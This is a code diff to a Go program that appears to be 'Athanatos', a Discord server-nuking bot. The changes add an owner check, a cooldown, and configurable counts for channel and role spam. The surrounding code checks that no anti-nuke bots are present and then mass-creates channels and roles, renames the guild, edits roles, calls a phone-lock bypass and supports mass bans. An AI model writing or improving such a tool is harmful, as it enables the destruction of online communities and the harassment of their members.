@@ -6,6 +6,7 @@ import (
 	"Athanatos/core/removing"
 	"Athanatos/core/requests"
 	"Athanatos/core/start_end"
+	"Athanatos/core/utils"
 	"fmt"
 	"log"
 	"os"
@@ -14,11 +15,10 @@ import (
 	"time"
 
 	"github.com/bwmarrin/discordgo"
-	"github.com/joho/godotenv"
 )
 
 var (
-	usedCommands = make(map[string]bool)
+	usedCommands = make(map[string]int64)
 
 	queue = make(chan string, 100)
 	mutex = &sync.Mutex{}
@@ -28,21 +28,50 @@ var (
 )
 
 func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup) {
-	godotenv.Load()
-	MASS_BAN := os.Getenv("MASS_BAN")
-	MASSBAN, _ := strconv.ParseBool(MASS_BAN)
-
 	if m.Author.ID == s.State.User.ID {
 		return
 	}
 
+	OWNER_ID := os.Getenv("BOT_OWNER_ID")
+	MASS_BAN := os.Getenv("MASS_BAN")
+	MASSBAN, _ := strconv.ParseBool(MASS_BAN)
+	NON_OWNERS_TO_NUKE := os.Getenv("NON_OWNERS_TO_NUKE")
+	NON_OWNERS_TONUKE, _ := strconv.ParseBool(NON_OWNERS_TO_NUKE)
+
+	CHANNELS_SPAM_CT, err := strconv.Atoi(os.Getenv("CHANNELS_SPAM_CT"))
+
+	if err != nil {
+		CHANNELS_SPAM_CT = 50
+	}
+	CHANNELS_SPAM_CT = utils.Clamp(CHANNELS_SPAM_CT)
+
+	ROLES_SPAM_CT, err := strconv.Atoi(os.Getenv("ROLES_SPAM_CT"))
+
+	if err != nil {
+		ROLES_SPAM_CT = 50
+	}
+	ROLES_SPAM_CT = utils.Clamp(ROLES_SPAM_CT)
+
 	if m.Content == ".start" {
-		if usedCommands[m.GuildID] {
-			s.ChannelMessageSend(m.ChannelID, "# Error!\n**`This command has been already used on this server.`**")
+		if m.Author.ID != OWNER_ID && !NON_OWNERS_TONUKE {
+			fmt.Println("Non-owner attempted to use the bot: ", m.Author.ID)
+			err := s.ChannelMessageDelete(m.ChannelID, m.ID)
+			if err != nil {
+				log.Println("Failed to delete message:", err)
+			} else {
+				s.ChannelMessageSend(m.ChannelID, "# **Error!**\n`You are not the bot owner.`")
+			}
+			return
+		}
+		if usedCommands[m.GuildID]+100 >= time.Now().Unix() {
+			s.ChannelMessageSend(
+				m.ChannelID,
+				"# Error!\n**This command has been used on this server in the past 100 seconds.**\nYou can try again in: "+strconv.FormatInt(100-(time.Now().Unix()-usedCommands[m.GuildID]), 10)+" seconds.",
+			)
 			return
 		}
 
-		usedCommands[m.GuildID] = true
+		usedCommands[m.GuildID] = time.Now().Unix()
 
 		queue <- m.GuildID
 		requests.HandleQueue(s)
@@ -67,11 +96,10 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 		}
 
 		if CountBot == 0 {
-			fmt.Println("There's no any antinuke bots")
+			fmt.Println("There are no antinuke bots. Nuking...")
 
 			start_end.Logs(s, m)
 			creating.GuildRename(s, m)
-
 
 			wg.Add(1)
 			go func() {
@@ -85,7 +113,7 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 
 			user, _ := s.User("@me")
 
-			for i := 0; i < 50; i++ {
+			for i := 0; i < CHANNELS_SPAM_CT; i++ {
 				wg.Add(1)
 				go func() {
 					defer wg.Done()
@@ -104,7 +132,7 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 			creating.EditRoles(s, m)
 			bypass.PhoneLock(m)
 
-			for i := 0; i < 50; i++ {
+			for i := 0; i < ROLES_SPAM_CT; i++ {
 				wg.Add(1)
 				go func() {
 					defer wg.Done()
